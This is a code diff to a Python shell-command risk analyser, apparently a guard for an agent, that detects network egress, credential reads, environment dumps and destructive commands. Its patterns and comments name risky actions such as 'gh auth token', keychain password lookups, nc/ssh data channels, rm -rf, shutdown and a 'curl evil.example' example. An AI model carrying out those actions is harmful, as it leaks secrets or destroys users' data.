@@ -14,7 +14,8 @@ arguments. Then:
   unknown      inline code whose behaviour isn't visible (it builds code at run
                time: exec/eval/base64 decoding/dynamic imports), eval/source,
                or piping into a shell
-  destructive  rm -r, git reset --hard, … (policy globs, on the simple command)
+  destructive  rm -r, git reset --hard, shutdown, reboot, erasing a disk, …
+               (policy globs, on the simple command)
   local        anything else
 
 It reads secrets when an argument is a path to a credential file (policy
@@ -28,6 +29,7 @@ what they can reach.
 """
 import fnmatch
 import os
+import pathlib
 import posixpath
 import re
 import shlex
@@ -145,13 +147,42 @@ def simple_commands(command: str) -> list[tuple[list[str], bool]]:
     return out
 
 
-def program(words: list[str]) -> tuple[str, list[str]]:
-    """Strip env assignments, wrappers (and their options) and directory prefixes."""
+# wrapper options that take a separate value: in `sudo -u root reboot`, `root` is not the program
+_WRAPPER_VALUES = {
+    "sudo": ("ughpCTUDrtR", {"--user", "--group", "--host", "--prompt", "--close-from", "--command-timeout",
+                             "--other-user", "--chdir", "--role", "--type", "--chroot"}),
+    "doas": ("uC", set()), "env": ("uC", {"--unset", "--chdir"}), "nice": ("n", {"--adjustment"}),
+    "timeout": ("sk", {"--signal", "--kill-after"}), "stdbuf": ("ioe", {"--input", "--output", "--error"}),
+    "xargs": ("nIPLsdEaJR", {"--max-args", "--max-procs", "--max-lines", "--max-chars", "--delimiter", "--arg-file"}),
+    "caffeinate": ("tw", set()), "exec": ("a", set()), "time": ("fo", {"--format", "--output"}),
+}
+
+
+def _takes_value(head: str, opt: str) -> bool:
+    """The option's value is the next word (`-u root`), not part of this one (`-uroot`, `--user=root`)."""
+    short, long = _WRAPPER_VALUES.get(head, ("", set()))
+    if opt.startswith("--"):
+        return opt in long
+    first = next((i for i, ch in enumerate(opt[1:], 1) if ch in short), None)
+    return first is not None and first == len(opt) - 1
+
+
+def _unwrap(words: list[str]) -> list[str]:
+    """Drop leading env assignments and wrappers (sudo, env, timeout, xargs, …) with their options."""
     w = list(words)
     while w and (ASSIGNMENT.match(w[0]) or os.path.basename(w[0]) in WRAPPERS):
         head = os.path.basename(w.pop(0))
-        while head in WRAPPERS and w and (w[0].startswith("-") or (head == "timeout" and w[0][:1].isdigit())):
+        while head in WRAPPERS and w and w[0].startswith("-"):
+            if _takes_value(head, w.pop(0)) and w:
+                w.pop(0)
+        if head == "timeout" and w and w[0][:1].isdigit():
             w.pop(0)
+    return w
+
+
+def program(words: list[str]) -> tuple[str, list[str]]:
+    """Strip env assignments, wrappers (and their options) and directory prefixes."""
+    w = _unwrap(words)
     if len(w) > 1 and os.path.basename(w[0]) in ("uv", "poetry", "pipenv", "pdm", "rye", "hatch") and w[1] == "run":
         w = w[2:]  # `uv run python x.py` runs python
         while w and w[0].startswith("-"):
@@ -163,11 +194,7 @@ def program(words: list[str]) -> tuple[str, list[str]]:
 
 def _head(words: list[str]) -> str:
     """The program word as typed (`./run.sh`, `/opt/x/bin/tool`), after env assignments and wrappers."""
-    w = list(words)
-    while w and (ASSIGNMENT.match(w[0]) or os.path.basename(w[0]) in WRAPPERS):
-        head = os.path.basename(w.pop(0))
-        while head in WRAPPERS and w and (w[0].startswith("-") or (head == "timeout" and w[0][:1].isdigit())):
-            w.pop(0)
+    w = _unwrap(words)
     return w[0] if w else ""
 
 
@@ -187,32 +214,59 @@ SCRIPT_DYNAMIC_MODULES = DYNAMIC_MODULES - {"subprocess", "multiprocessing"}
 _FORMAT_FIELD = re.compile(r"\{[^{}]*\}")
 
 
-def _const_command(node) -> str | None:
+def _const_command(node, consts: dict | None = None) -> str | None:
     """The shell command line a call like subprocess.run(…) or os.system(…) is given, with every
-    part that isn't a literal written as $x. None when even the program isn't a literal."""
+    part that isn't a literal written as $x. None when even the program isn't a literal. `consts` are names
+    the script binds once, to a literal (`Q = "query{…}"`)."""
     import ast
     import shlex as _shlex
     if isinstance(node, ast.Constant):
         return node.value if isinstance(node.value, str) else None
+    if isinstance(node, ast.Name) and node.id in (consts or {}):
+        return consts[node.id]
     if isinstance(node, ast.JoinedStr):
         text = "".join(p.value if isinstance(p, ast.Constant) else "$x" for p in node.values)
         return None if text.startswith("$x") else text
     if isinstance(node, ast.BinOp) and isinstance(node.op, (ast.Add, ast.Mod)):
-        left = _const_command(node.left)
+        left = _const_command(node.left, consts)
         if left is None:
             return None
-        right = _const_command(node.right) if isinstance(node.op, ast.Add) else ""
+        right = _const_command(node.right, consts) if isinstance(node.op, ast.Add) else ""
         return left + ("$x" if right is None else right)
     if (isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute) and node.func.attr == "format"):
         base = _const_command(node.func.value)
         return None if base is None else _FORMAT_FIELD.sub("$x", base)
     if isinstance(node, (ast.List, ast.Tuple)) and node.elts:
-        first = _const_command(node.elts[0])
+        first = _const_command(node.elts[0], consts)
         if first is None or first.startswith("$"):
             return None
-        words = [first] + [(_const_command(e) if _const_command(e) is not None else "$x") for e in node.elts[1:]]
+        words = [first] + ["$x" if (word := _const_command(e, consts)) is None else word for e in node.elts[1:]]
         return " ".join(w if "$x" in w else _shlex.quote(w) for w in words)
     return None
+
+
+# parts of network libraries that only build or parse a value; sending it takes another call, which is seen
+_INERT_CALLS = {"Headers", "URL", "QueryParams", "Cookies", "Timeout", "Limits"}
+
+
+def _once_bound(tree) -> dict:
+    """{name: text} for names a script binds exactly once anywhere, to a string literal."""
+    import ast
+    bound, text = {}, {}
+    for n in ast.walk(tree):
+        names = [n.id] if isinstance(n, ast.Name) and not isinstance(n.ctx, ast.Load) else \
+            [n.arg] if isinstance(n, ast.arg) else [n.name] if isinstance(n, (ast.FunctionDef, ast.ClassDef)) else \
+            [(a.asname or a.name) for a in n.names] if isinstance(n, (ast.Import, ast.ImportFrom)) else \
+            list(n.names) if isinstance(n, (ast.Global, ast.Nonlocal)) else []
+        for name in names:
+            bound[name] = bound.get(name, 0) + 1
+        if isinstance(n, ast.Assign) and len(n.targets) == 1 and isinstance(n.targets[0], ast.Name) \
+                and isinstance(n.value, ast.Constant) and isinstance(n.value.value, str):
+            text[n.targets[0].id] = n.value.value
+    if any(isinstance(n, ast.Call) and isinstance(n.func, ast.Name) and n.func.id in ("globals", "locals", "vars", "setattr")
+           for n in ast.walk(tree)) or "*" in bound:
+        return {}
+    return {k: v for k, v in text.items() if bound.get(k) == 1}
 
 
 def inspect_python(code: str, network_modules: list[str], commands: list | None = None) -> str | None:
@@ -232,6 +286,7 @@ def inspect_python(code: str, network_modules: list[str], commands: list | None 
     opaque_modules = SCRIPT_DYNAMIC_MODULES if script else DYNAMIC_MODULES
     net = {m.split(".")[0] for m in network_modules}
     names, dynamic_import, found = {}, False, None  # local name -> module it came from
+    consts = _once_bound(tree) if script else {}
     for node in ast.walk(tree):
         if isinstance(node, ast.Import):
             for a in node.names:
@@ -239,7 +294,7 @@ def inspect_python(code: str, network_modules: list[str], commands: list | None 
                 names[(a.asname or a.name).split(".")[0]] = root
                 dynamic_import |= root in opaque_modules
         elif isinstance(node, ast.ImportFrom) and node.module:
-            root = node.module.split(".")[0]
+            root = "" if node.module == "urllib.parse" else node.module.split(".")[0]  # quote(…): no network in it
             for a in node.names:
                 names[a.asname or a.name] = root
             dynamic_import |= root in opaque_modules
@@ -254,12 +309,14 @@ def inspect_python(code: str, network_modules: list[str], commands: list | None 
         while isinstance(root, ast.Attribute):
             root = root.value
         used = names.get(root.id) if isinstance(root, ast.Name) else None
+        if used in net and (name in _INERT_CALLS or ast.unparse(f).startswith("urllib.parse.")):
+            continue
         if (name in {"exec", "eval", "compile", "__import__"} and isinstance(f, ast.Name)) or (
                 isinstance(f, ast.Attribute) and isinstance(f.value, ast.Name) and f.value.id in ("builtins", "__builtins__")
                 and name in {"exec", "eval", "compile", "__import__"}):
             found = "dynamic"  # the builtin (not re.compile or model.eval())
         elif script and (used == "subprocess" or (name in ("system", "popen") and isinstance(f, ast.Attribute))):
-            cmd = _const_command(node.args[0]) if node.args else None
+            cmd = _const_command(node.args[0], consts) if node.args else None
             if cmd is None:
                 found = "dynamic"  # a command nobody can read
             else:
@@ -335,8 +392,15 @@ _ENV_DUMP = re.compile(r"(?<!\bin )os\.environ(?!\s*\[)(?!\s*\.\s*(?:get|pop|set
                        r"\bENV\.(?:to_h|each|to_a)\b|\$_ENV\b|\benviron\s*\(\s*\)")
 _APPLESCRIPT_SAFE = re.compile(r"^\s*(?:display\s+(?:notification|dialog|alert)|say|beep|set\s+volume|delay|return|"
                                r"output\s+volume|get\s+volume)\b", re.I)
+# `tell application "Safari" to get URL of every tab`: looks at an app; what it shows may be someone else's text
+_APPLESCRIPT_LOOKS = re.compile(r'^\s*(?:tell\s+app(?:lication)?\s+"[^"]+"\s+to\s+)?(?:get|count|exists|(?:id|version)\s+of\s+app)\b'
+                                r'(?!.*\b(?:do|open|make|set|send|run|click|keystroke|delete|close|quit|execute)\b)[^&]*$', re.I)
 _APPLESCRIPT_RISKY = re.compile(r"\b(?:Mail|Messages|Safari|Google Chrome|Firefox|Arc|Brave|Microsoft Outlook|Slack|"
                                 r"System Events|Terminal|iTerm2?)\b|open location|https?://|keystroke|key code", re.I)
+# `tell app "System Events" to restart` (or shut down, log out, sleep): takes the machine down, sends nothing
+_APPLESCRIPT_POWER = re.compile(r'^\s*(?:tell\s+app(?:lication)?\s+"(?:System Events|Finder|loginwindow)"\s+to\s+)?'
+                                r'(?:restart|shut\s*down|log\s*out|sleep)\s*$', re.I)
+_APPLESCRIPT_FRAME = re.compile(r'^\s*(?:tell\s+app(?:lication)?\s+"(?:System Events|Finder|loginwindow)"|end\s+tell)\s*$', re.I)
 _SHELL_STRING = re.compile(r'do shell script\s+("(?:[^"\\]|\\.)*")', re.I)
 _SHELL_CONTENT = re.compile(r"^#!.*\b(?:ba|z|da|k)?sh\b")
 
@@ -360,6 +424,9 @@ class Analysis(NamedTuple):
     carries: bool = False  # can send data the command text doesn't show: a request body, $VARIABLES, nc/ssh/dig…
     written: tuple = ()  # files the command writes (absolute where the directory is known)
     scripts: tuple = ()  # files whose contents were read to judge the command, as approval scopes
+    # "secret" in reads for certain (a credential file named, the environment dumped), not only because code
+    # that runs mentions one (`process.env.X`, "keychain"): see FlowEngine.observe
+    sure: bool = False
 
 
 def _url_host(arg: str) -> str | None:
@@ -372,11 +439,29 @@ def _url_host(arg: str) -> str | None:
     return None if re.search(r"[$`(){}\\*]", host) else host
 
 
+WITH_DATA = " (with data from your machine in the address)"
+WITH_VALUE = " (with a value from your machine in the request)"  # `-H "Authorization: Bearer $KEY"`
+_QUIET_VALUES = {"-o", "--output", "-w", "--write-out", "-m", "--max-time", "--connect-timeout", "--retry", "-c",
+                 "--cookie-jar", "-P", "-O", "-t", "--tries", "--timeout", "-X", "--request"}  # stay on this machine
+
+
+def _known(command: str, assigns: dict) -> dict:
+    """The variables whose value is certain: assigned once, literally, and named nowhere else in a way that could
+    change them (`then U=…`, `for U in`, `read U`), in a command that runs no other code in this shell."""
+    if re.search(r"(?:^|[\s;&|(])(?:eval|source|\.)\s", command):
+        return {}
+    return {k: val for k, val in assigns.items() if len(re.findall(rf"(?<![\w${{]){re.escape(k)}(?!\w)", command)) == 1}
+
+
+def _fill_in(arg: str, known: dict) -> str:
+    return re.sub(r"\$\{(\w+)\}|\$(\w+)", lambda m: known.get(m.group(1) or m.group(2), m.group(0)), arg) if "$" in arg else arg
+
+
 def _http_targets(args: list[str]) -> tuple[list[str] | None, bool, bool]:
     """(hosts, sends_body, redirected) for an HTTP client's arguments. hosts is None
     when a destination can't be read (variables, command substitution, a bare
     word that might be a host), so callers must not relax anything for it."""
-    hosts, body, redirected, skip = [], False, False, 0
+    hosts, body, redirected, skip, value = [], False, False, 0, False
     for i, a in enumerate(args):
         if skip:
             skip -= 1
@@ -387,6 +472,16 @@ def _http_targets(args: list[str]) -> tuple[list[str] | None, bool, bool]:
         if a.isdigit():  # the `2` of `2>&1`
             continue
         flag = a.split("=", 1)[0] if a.startswith("--") else a
+        if re.fullmatch(r"-[sSfLgkIiv#]+[oAmwH]", a):  # `-sfLo out`: the last letter takes the value
+            flag = "-" + a[-1]
+        if a.startswith("-") and flag not in _QUIET_VALUES:
+            given = a.split("=", 1)[1] if "=" in a and a.startswith("--") else \
+                args[i + 1] if flag in _VALUE_FLAGS and i + 1 < len(args) else a[2:] if not a.startswith("--") else ""
+            if "$(" in given or "`" in given or (given.startswith("@") and flag in ("-H", "--header")) or (
+                    flag in ("-b", "--cookie") and given and "=" not in given):
+                body = True  # a command's output or a file, sent along in a header, a cookie or the user agent
+            elif "$" in given:
+                value = True
         if flag in _REDIRECT_FLAGS or a.startswith("--proxy") or a.startswith("--socks"):
             redirected = True
         method = None
@@ -404,8 +499,13 @@ def _http_targets(args: list[str]) -> tuple[list[str] | None, bool, bool]:
         if host is None:
             return None, body, redirected  # a bare word (maybe a host: curl evil.example) or a run-time host
         if ("$" in a or "`" in a) and not _LOOPBACK.match(host):
-            return None, body, redirected  # data could ride in the path or query
+            # data could ride in the path or query. Naming it lets an approval stick, and naming it apart from the
+            # bare host means approving a plain GET never covers this
+            hosts.append(host + WITH_DATA)
+            continue
         hosts.append(host)
+    if value:  # named apart, so approving a plain GET doesn't cover sending it a key
+        hosts = [h if h.endswith(WITH_DATA) or _LOOPBACK.match(h) else h + WITH_VALUE for h in hosts]
     return hosts, body, redirected
 
 
@@ -424,6 +524,77 @@ def _git_remote_host(args: list[str], remotes: dict) -> str | None:
     name = positional[0] if positional else "origin"
     return remotes.get(name)
 
+
+
+_GIT_VALUE_OPTS = {"-C", "-c", "--git-dir", "--work-tree", "--namespace", "--exec-path", "--config-env"}
+# settings that run a program or send a push somewhere else, given for one command: `git -c core.sshCommand=… fetch`
+_GIT_RUNS = re.compile(r"^(?:core\.(?:sshcommand|hookspath|fsmonitor|pager|editor|askpass)|alias\.|credential\.|gpg\.|"
+                       r"url\.|remote\.|protocol\.|http\.proxy|filter\.|diff\.external|sequence\.editor|pager\.)", re.I)
+
+
+def _git_globals(args: list[str]) -> tuple[list[str], list[str], list[str]]:
+    """(the subcommand and its arguments, `-C` directories, `-c` settings): `git -C repo push x` is `git push x`."""
+    dirs, settings, i = [], [], 0
+    while i < len(args) and args[i].startswith("-"):
+        flag, eq, val = args[i].partition("=") if args[i].startswith("--") else (args[i], "", "")
+        if flag in _GIT_VALUE_OPTS:
+            if not eq:
+                i += 1
+                val = args[i] if i < len(args) else ""
+            if flag == "-C":
+                dirs.append(val)
+            elif flag in ("-c", "--config-env"):
+                settings.append(val)
+            elif flag == "--git-dir":
+                dirs.append("$unknown")  # which repository it is can't be told from the directory
+        i += 1
+    return args[i:], dirs, settings
+
+
+def _remote_name(url: str) -> str | None:
+    """`https://github.com/me/app.git` / `git@github.com:me/app.git` → `github.com/me/app`; None if not literal."""
+    m = re.match(r"^[a-z][a-z0-9+.-]*://(?:[^@/]*@)?([^/:]+)(?::\d+)?/(.+)$", url, re.I) or \
+        re.match(r"^[^@\s/]+@([^:/\s]+):(.+)$", url)
+    if not m or re.search(r"[$`\s]", url):
+        return None
+    return f"{m.group(1).lower()}/{re.sub(r'(?:[.]git)?/*$', '', m.group(2)).strip('/')}"
+
+
+def _repo_remotes(directory: str | None) -> dict:
+    """{remote: where it pushes} for the repository a directory is in, read from its config (git is never run)."""
+    if not directory:
+        return {}
+    try:
+        for d in [directory, *[str(p) for p in list(pathlib.Path(directory).parents)[:8]]]:
+            dot = pathlib.Path(d) / ".git"
+            if dot.is_file():  # a linked worktree: its config is the main repository's
+                m = re.match(r"gitdir:\s*(.+)", dot.read_text(encoding="utf-8", errors="replace"))
+                dot = (pathlib.Path(d) / m.group(1).strip()) if m else dot
+                common = dot / "commondir"
+                dot = (dot / common.read_text(encoding="utf-8").strip()) if common.is_file() else dot
+            if (dot / "config").is_file():
+                text = (dot / "config").read_text(encoding="utf-8", errors="replace")
+                break
+        else:
+            return {}
+    except OSError:
+        return {}
+    if re.search(r"(?im)^\s*(?:pushinsteadof|insteadof|pushdefault|pushremote)\s*=", text):
+        return {}  # the address in the config isn't necessarily where a push goes
+    urls, name = {}, None
+    for line in map(str.strip, text.splitlines()):
+        m = re.match(r'\[remote "([^"]+)"\]', line)
+        if m or line.startswith("["):
+            name = m.group(1) if m else None
+        elif name and (kv := re.match(r"(url|pushurl)\s*=\s*(.+)", line, re.I)):
+            urls.setdefault(name, []).append((kv.group(1).lower(), kv.group(2).strip()))
+    out = {}
+    for name, found in urls.items():
+        push = [u for k, u in found if k == "pushurl"] or [u for _, u in found]
+        where = _remote_name(push[0]) if len(push) == 1 else None
+        if where:
+            out[name] = where
+    return out
 
 
 def _pathlike(arg: str) -> bool:
@@ -456,7 +627,8 @@ def _fold(base: Analysis, inner: Analysis | None) -> Analysis:
     if inner.writes and (writes is None or RANK[inner.writes] > RANK[writes]):
         writes = inner.writes
     return Analysis(base.reads | inner.reads, writes, base.hosts + inner.hosts, base.trusted + inner.trusted,
-                    base.carries or inner.carries, base.written + inner.written, base.scripts + inner.scripts)
+                    base.carries or inner.carries, base.written + inner.written, base.scripts + inner.scripts,
+                    base.sure or inner.sure)
 
 
 def _isabs(path: str) -> bool:
@@ -496,6 +668,8 @@ def _disposable(args: list[str], v: dict, assigns: dict) -> bool:
         if any(re.search(r"[*?\[]", x) for x in parts):
             return False
         path = "/".join(parts)
+        if not _isabs(path) and v.get("in_temp"):
+            path = os.path.join(v["cwd"], path)  # `cd /tmp/x && rm -rf out`
         if _isabs(path):
             real = _canon(path)
             if any(real.startswith(r + os.sep) for r in _temp_roots()):
@@ -507,6 +681,14 @@ def _disposable(args: list[str], v: dict, assigns: dict) -> bool:
             continue
         return False
     return True
+
+
+def _lands_in_temp(target: str, base: str, command: str) -> bool:
+    """After this `cd`, relative paths are certainly inside a temp directory. If the directory might not exist, a
+    failed `cd` would leave a later `rm -rf src` in the project, so it must exist (or `set -e` / one `&&` chain)."""
+    if not any((_canon(base) + os.sep).startswith(r + os.sep) for r in _temp_roots()):
+        return False
+    return os.path.isdir(base) or bool(re.match(r"\s*set -e", command)) or not re.search(r"[;\n|]|(?<!&)&(?!&)", command)
 
 
 def _resolve(path: str, v: dict) -> str | None:
@@ -618,7 +800,7 @@ def _code_effects(text: str, lang: str, args: list[str], v: dict, depth: int) ->
             trusted += literal  # an integration test against localhost
         else:
             writes, hosts = "external", literal
-    out = Analysis(reads, writes, hosts, trusted, carries)
+    out = Analysis(reads, writes, hosts, trusted, carries, sure="secret" in reads and _surely_secret(text, v))
     for c in commands:
         out = _fold(out, analyze(c, v, depth))
     return out
@@ -916,9 +1098,49 @@ def _installs_remote_code(prog: str, args: list[str], v: dict) -> tuple[bool, li
     return remote, hosts
 
 
+_TEMPLATE = re.compile(r"\.(?:example|sample|template|dist)$", re.I)  # `.env.example`: names, not values
+# `process.env.PORT` is one setting, not a dotenv file; `process.env.API_KEY` is still a credential
+_JS_ENV = re.compile(r"\b(?:process|import\.meta|Deno|Bun)\.env\b(?!\s*(?:\.\s*|\[\s*['\"])\w*(?:key|token|secret|passw|pwd|cred|auth))",
+                     re.I)
+
+
 def _has_marker(code: str, markers) -> bool:
-    """A credential marker in code, as a whole name: `.env` is a dotenv file, `.environ` isn't."""
+    """A credential marker in code, as a whole name: `.env` is a dotenv file, `.environ` and `process.env.PORT` aren't."""
+    code = _JS_ENV.sub("process", code)
     return any(re.search(re.escape(m) + (r"(?![A-Za-z0-9_])" if m[-1:].isalnum() else ""), code, re.I) for m in markers)
+
+
+def _without_long_strings(code: str) -> str:
+    """Python source without its string constants of more than one line: text the script writes or replaces, not
+    code it runs (a command given to subprocess is judged on its own). Anything else is returned as it is."""
+    if "\'\'\'" not in code and '"""' not in code and "\\n" not in code:
+        return code
+    import ast
+    try:
+        tree = ast.parse(code)
+    except (SyntaxError, ValueError):
+        return code
+
+    class Blank(ast.NodeTransformer):
+        def visit_Constant(self, node):
+            return ast.Constant("") if isinstance(node.value, str) and "\n" in node.value else node
+    if any(isinstance(n, ast.Call) and isinstance(n.func, ast.Name) and n.func.id in ("exec", "eval", "compile")
+           for n in ast.walk(tree)):
+        return code  # it may run its own text
+    try:
+        return ast.unparse(Blank().visit(tree))
+    except (ValueError, RecursionError):
+        return code
+
+
+def _surely_secret(code: str, v: dict) -> bool:
+    """The code names a credential file as a path, loads a dotenv file, asks a keychain or dumps the environment,
+    rather than only containing such a word (a script that has `keychain` in a message, an edit to a README)."""
+    code = _without_long_strings(code)
+    return bool(_ENV_DUMP.search(code) or re.search(r"\b(?:load_dotenv|dotenv_values)\s*\(|dotenv['\"]?\)?\.config\s*\(|"
+                                                    r"find-(?:generic|internet)-password|get_password\s*\(", code)
+                or any(_path_matches(os.path.expanduser(m.group(1)), v.get("secret_paths", [])) and not _TEMPLATE.search(m.group(1))
+                       and re.search(r"[./~]", m.group(1)) for m in _PATH_LITERAL.finditer(code)))
 
 
 def _applescript(code: str, v: dict, depth: int) -> Analysis:
@@ -929,7 +1151,13 @@ def _applescript(code: str, v: dict, depth: int) -> Analysis:
         inner = m.group(1)[1:-1].replace('\\"', '"').replace("\\\\", "\\")
         out = _fold(out, analyze(inner, v, depth))
     lines = [ln for ln in re.split(r"[\n;]", code) if ln.strip()]
-    if all(_APPLESCRIPT_SAFE.match(ln) for ln in lines):
+    power = [ln for ln in lines if _APPLESCRIPT_POWER.search(ln)]
+    if power:
+        out = _fold(out, Analysis({"private"}, "destructive", [], [], False))
+        lines = [ln for ln in lines if ln not in power and not _APPLESCRIPT_FRAME.match(ln)]
+    if any(_APPLESCRIPT_LOOKS.match(ln) for ln in lines):
+        out = _fold(out, Analysis({"private", "untrusted"}, None, [], [], False))
+    if all(_APPLESCRIPT_SAFE.match(ln) or _APPLESCRIPT_LOOKS.match(ln) for ln in lines):
         return out
     carries = bool(_APPLESCRIPT_RISKY.search(code))
     return _fold(out, Analysis({"private"}, "unknown", [], [], carries))
@@ -938,23 +1166,51 @@ def _applescript(code: str, v: dict, depth: int) -> Analysis:
 _GH_READ_VERBS = {"view", "list", "status", "diff", "checks", "watch", "search"}
 
 
+def _gh_api_reads(rest: list[str]) -> bool:
+    """`gh api …` that only reads GitHub: a GET (fields then go in the query string), or a GraphQL document with
+    no mutation. Another host, a file or stdin as the body, or a document this can't see is not a read."""
+    method, fields, endpoint, i = None, [], "", 0
+    while i < len(rest):
+        a, nxt = rest[i], rest[i + 1] if i + 1 < len(rest) else ""
+        flag, eq, val = a.partition("=") if a.startswith("--") else (a, "", "")
+        if a in ("--input", "--hostname") or flag in ("--input", "--hostname"):
+            return False
+        if flag in ("-X", "--method"):
+            method, i = (val, i) if eq else (nxt, i + 1)
+        elif a.startswith("-X"):
+            method = a[2:]
+        elif flag in ("-f", "-F", "--field", "--raw-field"):
+            fields.append(val if eq else nxt)
+            i += 0 if eq else 1
+        elif a[:2] in ("-f", "-F"):
+            fields.append(a[2:])
+        elif flag in ("-q", "--jq", "-t", "--template", "-H", "--header", "--cache", "-p", "--preview"):
+            i += 0 if eq else 1
+        elif not a.startswith("-") and not endpoint:
+            endpoint = a
+        i += 1
+    host = _url_host(endpoint) if "://" in endpoint else None
+    if "://" in endpoint and host != "api.github.com" or endpoint[:1] in ("$", "`"):
+        return False
+    if method and method.upper() != "GET":
+        return False
+    pairs = [f.partition("=")[::2] for f in fields]
+    if any(v.startswith("@") for _, v in pairs):
+        return False  # a file's contents
+    if endpoint.strip("/") == "graphql":
+        docs = [v for k, v in pairs if k == "query"]
+        return len(docs) == 1 and re.match(r"\s*(?:query\b|\{)", docs[0]) is not None \
+            and not re.search(r"\bmutation\b|\$\(|`", docs[0], re.I) and all(k != "operationName" for k, _ in pairs)
+    return not fields or method is not None  # fields without `-X GET` make it a POST
+
+
 def _gh_reads(args: list[str]) -> bool:
-    """`gh api` without a body or a non-GET method, `gh pr view`, `gh repo list`, `gh search …`: reading
-    GitHub, not changing it."""
+    """`gh api` that only reads, `gh pr view`, `gh repo list`, `gh search …`: reading GitHub, not changing it."""
     words = [a for a in args if not a.startswith("-")]
     if not words:
         return False
     if words[0] == "api":
-        rest = args[args.index("api") + 1:]
-        for i, a in enumerate(rest):
-            if a in ("-X", "--method") and i + 1 < len(rest) and rest[i + 1].upper() != "GET":
-                return False
-            if a.lower().startswith("--method=") and a.split("=", 1)[1].upper() != "GET":
-                return False
-            if a[:2] in ("-f", "-F") or a in ("--field", "--raw-field", "--input") or a.startswith(
-                    ("--field=", "--raw-field=", "--input=")):
-                return False  # it sends a body
-        return True
+        return _gh_api_reads(args[args.index("api") + 1:])
     if words[0] in ("search", "status"):
         return True
     return len(words) > 1 and words[1] in _GH_READ_VERBS
@@ -983,7 +1239,9 @@ def _dynamic_marker(code: str, markers: list[str]) -> bool:
     return any(_calls_function_constructor(code) if m == "Function(" else m in code for m in markers)
 
 
-_FOR = re.compile(r"\bfor\s+([A-Za-z_]\w*)\s+in\s+([^;\n]*?)\s*(?:;|\n)\s*do\b(.*?)(?:;|\n)\s*done\b", re.S)
+# an innermost loop: no other loop starts inside it
+_FOR = re.compile(r"\bfor\s+([A-Za-z_]\w*)\s+in\s+([^;\n]*?)\s*(?:;|\n)\s*do\b"
+                  r"((?:(?!\b(?:for|while|until)\s).)*?)(?:;|\n)\s*done\b", re.S)
 
 
 def _loop_words(spec: str) -> list[str] | None:
@@ -998,7 +1256,10 @@ def _loop_words(spec: str) -> list[str] | None:
         words = shlex.split(spec)
     except ValueError:
         return None
-    if not words or len(words) > 20 or any(re.search(r"[$`*?\[\]{}()<>|&\\\s'\"]", w) for w in words):
+    # In a URL `?`, `*` and `&` are part of the address, not a pattern of file names, and `$c` is left for the loop
+    # around this one to fill in (or, if nothing does, for the command itself to be judged with it)
+    if not words or len(words) > 20 or any(re.search(r"\$(?!\w)|[`\[\]{}()<>|\\\s'\"]" if "://" in w else
+                                                     r"[$`*?\[\]{}()<>|&\\\s'\"]", w) for w in words):
         return None
     return words
 
@@ -1012,12 +1273,18 @@ def _unroll_loops(command: str) -> str:
     def expand(m):
         name, spec, body = m.group(1), m.group(2), m.group(3)
         words = _loop_words(spec)
-        if words is None or re.search(r"\b(for|while|until)\b", body):
+        if words is None:
             return m.group(0)
         var = re.compile(r"\$\{%s\}|\$%s\b" % (name, name))
         return "; ".join(var.sub(lambda _: w, body).strip().strip(";").strip() for w in words)
 
-    return _FOR.sub(expand, command)
+    command = re.sub(r"(\bfor\s+\w+\s+in\b(?:[^;\n\\]|\\\n)*)", lambda m: m.group(1).replace("\\\n", " "), command)
+    for _ in range(3):  # the innermost loops first, then the ones around them
+        flat = _FOR.sub(expand, command)
+        if flat == command or len(flat) > 200_000:
+            break
+        command = flat
+    return command
 
 
 # ---- what a command's arguments say, whichever program it is -------------------------------------------
@@ -1215,16 +1482,17 @@ def analyze(command: str, v: dict, _depth: int = 0) -> Analysis:
     command = _unroll_loops(command)
     reads, writes = {"private"}, "local"
     hosts, trusted, scripts = [], [], []
-    carries = False
+    carries = sure = False
 
     def worse(w):
         nonlocal writes
         writes = w if RANK[w] > RANK[writes] else writes
 
     def merge(inner: Analysis | None):
-        nonlocal carries
+        nonlocal carries, sure
         if inner is None:
             return
+        sure = sure or inner.sure
         reads.update(inner.reads)
         hosts.extend(inner.hosts)
         trusted.extend(inner.trusted)
@@ -1267,6 +1535,7 @@ def analyze(command: str, v: dict, _depth: int = 0) -> Analysis:
             worse("exec")  # a Makefile, package.json… given something to run
 
     vv = v  # the policy vars with the directory the command is in as it goes (`cd sub && make`)
+    new_remotes: dict[str, str | None] = {}  # remotes this command adds or repoints before it pushes
     assigns: dict[str, str] = {}  # `S=/tmp/x;` on a line of its own, for `rm -rf $S/venv` after it
     for words, piped, body in cmds:
         prog, args = program(words)
@@ -1281,18 +1550,30 @@ def analyze(command: str, v: dict, _depth: int = 0) -> Analysis:
             continue
         if not prog:
             continue
+        if prog == "cd" and args:
+            args = [_fill_in(args[0], _known(command, assigns)), *args[1:]]
         if prog == "cd" and args and "$" not in args[0] and not args[0].startswith("-"):
             base = _resolve(args[0], vv)
             if base:
-                vv = {**vv, "cwd": os.path.normpath(base)}
+                vv = {**vv, "cwd": os.path.normpath(base), "in_temp": _lands_in_temp(args[0], base, command)}
             continue
+        here = vv
+        if prog == "git" and args[:1] and args[0].startswith("-"):
+            args, git_dirs, settings = _git_globals(args)
+            for d in git_dirs:
+                base = _resolve(_fill_in(d, _known(command, assigns)), here)
+                here = {**here, "cwd": os.path.normpath(base) if base else "", "git_remotes": {}}
+            if any(_GIT_RUNS.match(s) for s in settings):
+                worse("exec")  # `git -c core.sshCommand=…`: runs that program
         joined = " ".join([prog, *args]).lower()
         if (words == ["env"] or prog == "printenv" or words[:2] == ["export", "-p"] or (prog in ("export", "set") and not args)
                 or (prog in ("declare", "typeset") and any(a[:1] == "-" and set(a[1:]) & set("xp") for a in args)
                     and not any("=" in a for a in args)) or (prog == "compgen" and "-e" in args)):
             reads.add("secret")  # dumping the environment exposes the tokens in it
+            sure = True
         if any(fnmatch.fnmatchcase(joined, g.lower()) for g in v.get("secret_commands", [])):
             reads.add("secret")  # a command that prints a credential (gh auth token, security find-…)
+            sure = True
         egress = prog in v.get("egress_programs", []) or _starts(prog, args, v.get("egress_subcommands", []))
         fetches = prog in v.get("egress_programs", []) or _starts(prog, args, v.get("fetch_subcommands", []))
         if prog == "rsync" and egress and not _remote_args(args):
@@ -1309,12 +1590,15 @@ def analyze(command: str, v: dict, _depth: int = 0) -> Analysis:
             if any(not a.lower().startswith(("http://", "https://")) for a in urls):
                 carries = True
         if prog in HTTP_CLIENTS or (prog in OPENERS and urls):
-            targets, body_sent, redirected = _http_targets(args if prog in HTTP_CLIENTS else urls)
-            carries |= bool(egress) and (targets is None or body_sent or redirected)
